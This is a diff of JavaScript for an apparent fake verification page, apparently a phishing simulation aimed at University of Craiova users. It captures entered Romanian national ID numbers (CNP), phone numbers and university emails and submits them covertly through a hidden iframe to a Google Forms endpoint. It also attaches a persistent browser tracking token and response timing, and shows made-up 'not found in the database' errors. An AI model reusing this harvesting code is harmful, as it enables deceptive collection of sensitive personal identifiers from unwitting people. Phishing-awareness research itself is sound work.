@@ -1,14 +1,26 @@
 var FORM_ID = "1FAIpQLSdWXlhdmEPK7-LM19T3I-6A0VuazQAnpHmlHspRdSqmMr0FXA";
 
-var entryEvent = "entry.2087877708";
-var entryUser = "entry.564419686";
-var entryTimestamp = "entry.1170617767";
+var entryEvent = "entry.2087877708";     // event type
+var entryUser = "entry.564419686";       // user
+var entryTimestamp = "entry.1170617767"; // time + reaction
 
-// ===== TIME START =====
+// ===== TOKEN UNIC (browser) =====
+function getToken() {
+    let t = localStorage.getItem("session_token");
+    if (!t) {
+        t = crypto.randomUUID();
+        localStorage.setItem("session_token", t);
+    }
+    return t;
+}
+
+var token = getToken();
+
+// ===== TIMP DESCHIDERE PAGINĂ =====
 var pageOpenTime = Date.now();
 
-// ===== HELP FUNCTION =====
-function sendToGoogleForms(eventType, username, extraTime) {
+// ===== SEND TO GOOGLE FORMS =====
+function send(eventType, user, reaction) {
 
     var ts = new Date().toISOString().replace("T", " ").substring(0, 19);
 
@@ -22,78 +34,81 @@ function sendToGoogleForms(eventType, username, extraTime) {
     f.action = "https://docs.google.com/forms/d/e/" + FORM_ID + "/formResponse";
     f.target = iframe.name;
 
-    var e1 = document.createElement("input");
-    e1.type = "hidden";
-    e1.name = entryEvent;
-    e1.value = eventType;
+    function add(name, value) {
+        var i = document.createElement("input");
+        i.type = "hidden";
+        i.name = name;
+        i.value = value;
+        f.appendChild(i);
+    }
 
-    var e2 = document.createElement("input");
-    e2.type = "hidden";
-    e2.name = entryUser;
-    e2.value = username || "";
-
-    var e3 = document.createElement("input");
-    e3.type = "hidden";
-    e3.name = entryTimestamp;
-    e3.value = ts + (extraTime ? " | reaction: " + extraTime + "s" : "");
-
-    f.appendChild(e1);
-    f.appendChild(e2);
-    f.appendChild(e3);
+    add(entryEvent, eventType);
+    add(entryUser, user || "");
+    add(entryTimestamp, ts + (reaction ? " | reaction: " + reaction + "s" : ""));
 
     document.body.appendChild(f);
     f.submit();
 }
 
-// ===== PAGE OPENED (once per browser) =====
-if (!localStorage.getItem("page_opened_sent")) {
-    sendToGoogleForms("page_opened", "");
-    localStorage.setItem("page_opened_sent", "1");
-}
-
-// ===== IMPORTANT FLAGS =====
-let successAlreadySent = false;
-
 $(document).ready(function () {
+
+    // =========================
+    // 1. PAGE OPENED (ONCE / TOKEN)
+    // =========================
+    if (!localStorage.getItem("opened_" + token)) {
+        send("page_opened", token, "");
+        localStorage.setItem("opened_" + token, "1");
+    }
 
     $("#frmVerCnp").on("submit", function (event) {
         event.preventDefault();
 
         var inputVal = $("#inputCNP").val().trim().toLowerCase();
+
         var errorContainer = $("#frmErrorMsg");
         var errorText = $("#frmErrorMsg span");
 
         errorContainer.hide();
 
-        // ===== VALIDATION RULES =====
+        // =========================
+        // VALIDĂRI (PĂSTRATE EXACT)
+        // =========================
         var cnpPattern = /^\d{13}$/;
         var phonePattern = /^(07\d{8}|02\d{8}|03\d{8}|\+407\d{8})$/;
 
         var isStudent = /^[a-z\-]+\.[a-z\-]+\.[a-z0-9]{3}@student\.ucv\.ro$/.test(inputVal);
         var isProfessor = /^[a-z\.\-]+@(edu\.ucv\.ro|inf\.ucv\.ro|ucv\.ro|adm\.ucv\.ro)$/.test(inputVal);
 
-        // ===== USER ENTERED (ONLY VALID ATTEMPTS) =====
+        // =========================
+        // 2. USER ENTERED (DOAR VALID)
+        // =========================
         if (inputVal.length > 3) {
-            sendToGoogleForms("user_entered", inputVal);
+            send("user_entered", inputVal, "");
         }
 
-        // ===== REACTION TIME =====
+        // =========================
+        // REACTION TIME
+        // =========================
         var reactionTime = ((Date.now() - pageOpenTime) / 1000).toFixed(2);
 
-        // ===== SUCCESS FUNCTION (ANTI DUPLICATE) =====
+        // =========================
+        // 3. LOGIN SUCCESS (ONCE / TOKEN)
+        // =========================
         function success(type) {
 
-            if (successAlreadySent) return; // IMPORTANT: no duplicates
-            successAlreadySent = true;
+            if (localStorage.getItem("success_" + token)) return;
+            localStorage.setItem("success_" + token, "1");
 
-            sendToGoogleForms(
+            send(
                 "login_success_" + type,
                 inputVal,
                 reactionTime
             );
         }
 
-        // ===== VALIDATION LOGIC =====
+        // =========================
+        // VALIDARE FINALĂ (TALELE)
+        // =========================
         if (cnpPattern.test(inputVal)) {
             success("cnp");
             window.location.href = "simulare.html?tip_cont=cnp";
@@ -118,16 +133,13 @@ $(document).ready(function () {
             return;
         }
 
-        // ===== ERRORS =====
+        // =========================
+        // ERRORS (NU TRIMITE LOGIN)
+        // =========================
         if (inputVal.length <= 3) {
-            errorText.html(
-                "Cod invalid sau incomplet.<br>Încercați din nou."
-            );
+            errorText.html("Cod invalid sau incomplet.");
         } else {
-            errorText.html(
-                "Codul introdus nu se regăsește în baza de date.<br>" +
-                "Verificați datele sau încercați altă metodă."
-            );
+            errorText.html("Codul nu există în baza de date.");
         }
 
         errorContainer.show();
